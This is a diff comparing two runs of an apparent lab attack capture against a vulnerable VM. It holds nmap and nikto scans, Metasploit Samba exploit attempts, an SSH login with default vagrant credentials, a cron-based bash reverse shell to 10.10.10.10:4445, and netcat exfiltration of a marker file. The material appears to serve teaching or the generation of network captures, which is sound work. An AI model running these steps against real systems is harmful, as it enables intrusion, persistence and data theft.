@@ -1,9 +1,10 @@
+[rsh kali try 1 rc=0: Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.]
 Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
 [sudo] password for kali: === start the capture ===
 === 4.1 reconnaissance: nmap -sS -sV -p- ===
-Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-14 07:35 -0500
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-14 08:20 -0500
 Nmap scan report for 10.10.10.20
-Host is up (0.00059s latency).
+Host is up (0.00085s latency).
 Not shown: 65524 filtered tcp ports (no-response)
 PORT     STATE  SERVICE     VERSION
 21/tcp   open   ftp         ProFTPD 1.3.5
@@ -17,11 +18,11 @@ PORT     STATE  SERVICE     VERSION
 6697/tcp open   irc         UnrealIRCd
 8080/tcp open   http        Jetty 8.1.7.v20120910
 8181/tcp closed intermapper
-MAC Address: 08:00:27:11:F9:5D (Oracle VirtualBox virtual NIC)
+MAC Address: 08:00:27:4D:C5:A5 (Oracle VirtualBox virtual NIC)
 Service Info: Hosts: 127.0.1.1, UBUNTU, irc.TestIRC.net; OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 97.17 seconds
+Nmap done: 1 IP address (1 host up) scanned in 95.61 seconds
 === 4.1b web root probe ===
 <!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 3.2 Final//EN">
 <html>
@@ -57,16 +58,16 @@ http_code=200
 + Target Hostname:    10.10.10.20
 + Target Port:        80
 + Platform:           Unknown
-+ Start Time:         2026-12-14 07:37:18 (GMT-5)
++ Start Time:         2026-12-14 08:21:38 (GMT-5)
 ---------------------------------------------------------------------------
 + Server: Apache/2.4.7 (Ubuntu)
 + [750500] /: Directory indexing found. See: CWE-548
 + No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
-+ [999990] OPTIONS: Allowed HTTP Methods: POST, OPTIONS, GET, HEAD .
++ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD, POST, OPTIONS .
 + [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
-+ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
 + [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
 + [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
++ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
 + [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
 + [600050] Apache/2.4.7 appears to be outdated (current is at least 2.4.68).
 + [750500] /./: Directory indexing found. See: CWE-548
@@ -92,7 +93,7 @@ http_code=200
 + [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
 + [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
 + 8225 requests: 0 errors and 30 items reported on the remote host
-+ End Time:           2026-12-14 07:37:38 (GMT-5) (20 seconds)
++ End Time:           2026-12-14 08:22:02 (GMT-5) (24 seconds)
 ---------------------------------------------------------------------------
 + 1 host(s) tested
 === 4.3-4.7 metasploit stages ===
@@ -107,10 +108,10 @@ resource (/tmp/part4.rc)> setg LPORT 4444
 LPORT => 4444
 resource (/tmp/part4.rc)> setg ExitOnSession false
 ExitOnSession => false
-resource (/tmp/part4.rc)> echo === 4.3 smb_version ===
-[*] exec: echo === 4.3 smb_version ===
+resource (/tmp/part4.rc)> echo === stage 3a smb_version ===
+[*] exec: echo === stage 3a smb_version ===
 
-=== 4.3 smb_version ===
+=== stage 3a smb_version ===
 resource (/tmp/part4.rc)> use auxiliary/scanner/smb/smb_version
 resource (/tmp/part4.rc)> run
 /usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/recog-3.1.35/lib/recog/fingerprint/regexp_factory.rb:34: warning: nested repeat operator '+' and '?' was replaced with '*' in regular expression
@@ -119,10 +120,10 @@ resource (/tmp/part4.rc)> run
 [*] 10.10.10.20:445       -   SMB signing is not required
 [*] 10.10.10.20           - Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
-resource (/tmp/part4.rc)> echo === 4.3 ssh_version ===
-[*] exec: echo === 4.3 ssh_version ===
+resource (/tmp/part4.rc)> echo === stage 3b ssh_version ===
+[*] exec: echo === stage 3b ssh_version ===
 
-=== 4.3 ssh_version ===
+=== stage 3b ssh_version ===
 resource (/tmp/part4.rc)> use auxiliary/scanner/ssh/ssh_version
 resource (/tmp/part4.rc)> run
 [*] 10.10.10.20 - Key Fingerprint: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGnTNWyunssDVqb3w9GGBT672JYX2FGIIeoidxxYrGxS
@@ -197,19 +198,19 @@ resource (/tmp/part4.rc)> run
 
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
-resource (/tmp/part4.rc)> echo === 4.3 http_version ===
-[*] exec: echo === 4.3 http_version ===
+resource (/tmp/part4.rc)> echo === stage 3c http_version ===
+[*] exec: echo === stage 3c http_version ===
 
-=== 4.3 http_version ===
+=== stage 3c http_version ===
 resource (/tmp/part4.rc)> use auxiliary/scanner/http/http_version
 resource (/tmp/part4.rc)> run
 [+] 10.10.10.20:80 Apache/2.4.7 (Ubuntu)
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
-resource (/tmp/part4.rc)> echo === 4.4 foothold usermap_script ===
-[*] exec: echo === 4.4 foothold usermap_script ===
+resource (/tmp/part4.rc)> echo === stage 4a foothold attempt usermap_script ===
+[*] exec: echo === stage 4a foothold attempt usermap_script ===
 
-=== 4.4 foothold usermap_script ===
+=== stage 4a foothold attempt usermap_script ===
 resource (/tmp/part4.rc)> use exploit/multi/samba/usermap_script
 [*] No payload configured, defaulting to cmd/unix/reverse_netcat
 resource (/tmp/part4.rc)> set PAYLOAD cmd/unix/reverse
@@ -219,11 +220,7 @@ RPORT => 445
 resource (/tmp/part4.rc)> run
 [*] Started reverse TCP double handler on 10.10.10.10:4444 
 [*] Exploit completed, but no session was created.
-resource (/tmp/part4.rc)> sleep 25
-resource (/tmp/part4.rc)> echo === 4.5 post exploitation ===
-[*] exec: echo === 4.5 post exploitation ===
-
-=== 4.5 post exploitation ===
+resource (/tmp/part4.rc)> sleep 20
 resource (/tmp/part4.rc)> sessions -l
 
 Active sessions
@@ -231,28 +228,47 @@ Active sessions
 
 No active sessions.
 
-resource (/tmp/part4.rc)> sessions -C "id; uname -a; head -20 /etc/passwd; netstat -ant | head -20"
-[-] Please specify valid session identifier(s) using -i
-resource (/tmp/part4.rc)> echo === 4.6 meterpreter upgrade ===
-[*] exec: echo === 4.6 meterpreter upgrade ===
+resource (/tmp/part4.rc)> echo === stage 4b session with the account the image ships with ===
+[*] exec: echo === stage 4b session with the account the image ships with ===
 
-=== 4.6 meterpreter upgrade ===
-resource (/tmp/part4.rc)> sessions -u 1
-[-] Invalid session identifier: 1
-resource (/tmp/part4.rc)> sleep 25
+=== stage 4b session with the account the image ships with ===
+resource (/tmp/part4.rc)> use auxiliary/scanner/ssh/ssh_login
+resource (/tmp/part4.rc)> set USERNAME vagrant
+USERNAME => vagrant
+resource (/tmp/part4.rc)> set PASSWORD vagrant
+PASSWORD => vagrant
+resource (/tmp/part4.rc)> set CreateSession true
+CreateSession => true
+resource (/tmp/part4.rc)> run
+[*] Starting bruteforce
+[*] 10.10.10.20:22 SSH - Testing User/Pass combinations
+[+] Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
+[*] SSH session 1 opened (10.10.10.10:38615 -> 10.10.10.20:22) at 2026-12-14 08:23:20 -0500
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/part4.rc)> sleep 20
 resource (/tmp/part4.rc)> sessions -l
 
 Active sessions
 ===============
 
-No active sessions.
+  Id  Name  Type         Information                   Connection
+  --  ----  ----         -----------                   ----------
+  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:38615 -> 10.10.10.20:22 (10.10.10.20)
 
-resource (/tmp/part4.rc)> sessions -C "getuid; sysinfo"
-[-] Please specify valid session identifier(s) using -i
-resource (/tmp/part4.rc)> echo === 4.7 persistence and C2 ===
-[*] exec: echo === 4.7 persistence and C2 ===
+resource (/tmp/part4.rc)> echo === stage 5a post exploitation over that session ===
+[*] exec: echo === stage 5a post exploitation over that session ===
 
-=== 4.7 persistence and C2 ===
+=== stage 5a post exploitation over that session ===
+resource (/tmp/part4.rc)> sessions -C "id; uname -a; hostname; ls /"
+[-] Session #1 is not a Meterpreter shell. Skipping...
+resource (/tmp/part4.rc)> sleep 10
+resource (/tmp/part4.rc)> echo === stage 5b persistence and the second channel ===
+[*] exec: echo === stage 5b persistence and the second channel ===
+
+=== stage 5b persistence and the second channel ===
+resource (/tmp/part4.rc)> sessions -C "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -; crontab -l"
+[-] Session #1 is not a Meterpreter shell. Skipping...
 resource (/tmp/part4.rc)> use exploit/multi/handler
 [*] Using configured payload generic/shell_reverse_tcp
 resource (/tmp/part4.rc)> set PAYLOAD cmd/unix/reverse_bash
@@ -264,35 +280,58 @@ ExitOnSession => false
 resource (/tmp/part4.rc)> exploit -j
 [*] Exploit running as background job 0.
 [*] Exploit completed, but no session was created.
-resource (/tmp/part4.rc)> sleep 10
+resource (/tmp/part4.rc)> sleep 170
 [*] Started reverse TCP handler on 10.10.10.10:4445 
-resource (/tmp/part4.rc)> sessions -C "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -"
-[-] Please specify valid session identifier(s) using -i
-resource (/tmp/part4.rc)> sleep 160
-resource (/tmp/part4.rc)> echo === 4.7 the session that opened by itself ===
-[*] exec: echo === 4.7 the session that opened by itself ===
+resource (/tmp/part4.rc)> echo === stage 5c the session that opened by itself ===
+[*] exec: echo === stage 5c the session that opened by itself ===
 
-=== 4.7 the session that opened by itself ===
+=== stage 5c the session that opened by itself ===
 resource (/tmp/part4.rc)> sessions -l
 
 Active sessions
 ===============
 
-No active sessions.
+  Id  Name  Type         Information                   Connection
+  --  ----  ----         -----------                   ----------
+  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:38615 -> 10.10.10.20:22 (10.10.10.20)
 
 resource (/tmp/part4.rc)> sessions -C "crontab -r; crontab -l"
-[-] Please specify valid session identifier(s) using -i
+[-] Session #1 is not a Meterpreter shell. Skipping...
 resource (/tmp/part4.rc)> spool off
 [*] Spooling is now disabled
 resource (/tmp/part4.rc)> exit
+[*] You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
+[-] Unknown command: kali. Run the help command for more details.
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
+[*] You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
 === 4.8 exfiltration of the marker file ===
-CNE417_EXFIL_MARKER lab evidence Mon Dec 14 12:42:18 PM UTC 2026
+CNE417_EXFIL_MARKER lab evidence Mon Dec 14 01:26:51 PM UTC 2026
 listening on [any] 9001 ...
-/tmp/part4.sh: line 28: sshpass: command not found
-/tmp/part4.sh: line 29: sshpass: command not found
+
+ssh: connect to host 10.10.10.20 port 2220: Connection timed out
+ssh: connect to host 10.10.10.20 port 2220: Connection timed out
 --- received on kali over netcat:
 --- the same file over scp (encrypted):
-/tmp/part4.sh: line 33: sshpass: command not found
+ssh: connect to host 10.10.10.20 port 2220: Connection timed out
 cat: /tmp/exfil-received-scp.txt: No such file or directory
 === stop the capture ===
 File name:           /home/kali/cne417/pcaps/part4-custom-attack.pcap
@@ -300,19 +339,19 @@ File type:           Wireshark/tcpdump/... - pcap
 File encapsulation:  Ethernet
 File timestamp precision:  microseconds (6)
 Packet size limit:   file hdr: 262144 bytes
-Number of packets:   149 k
+Number of packets:   150 k
 File size:           21 MB
 Data size:           18 MB
-Capture duration:    392.308775 seconds
-Earliest packet time: 2026-12-14 07:35:40.744246
-Latest packet time:   2026-12-14 07:42:13.053021
-Data byte rate:      47 kBps
-Data bit rate:       379 kbps
-Average packet size: 124.27 bytes
-Average packet rate: 382 packets/s
-SHA256:              adfd379183e9a9305a9a73719b55f69698565faea72fa607b4edbe9944e15bda
-SHA1:                7b49f22cf1874a11b46d2c5e211317b1e7d2f72e
-Strict time order:   True
+Capture duration:    809.501786 seconds
+Earliest packet time: 2026-12-14 08:19:56.771265
+Latest packet time:   2026-12-14 08:33:26.273051
+Data byte rate:      23 kBps
+Data bit rate:       184 kbps
+Average packet size: 124.11 bytes
+Average packet rate: 185 packets/s
+SHA256:              2b20e09fe2b1fb7baadfbeb854c25efe3015e816ef4a3601d37bab6579f3ad57
+SHA1:                ab953ee8869c0ba43bf01614ea6dc82870dfa274
+Strict time order:   False
 Number of interfaces in file: 1
 Interface #0 info:
                      Encapsulation = Ethernet (1 - ether)
@@ -320,4 +359,4 @@ Interface #0 info:
                      Time precision = microseconds (6)
                      Time ticks per second = 1000000
                      Number of stat entries = 0
-                     Number of packets = 149910
+                     Number of packets = 150116
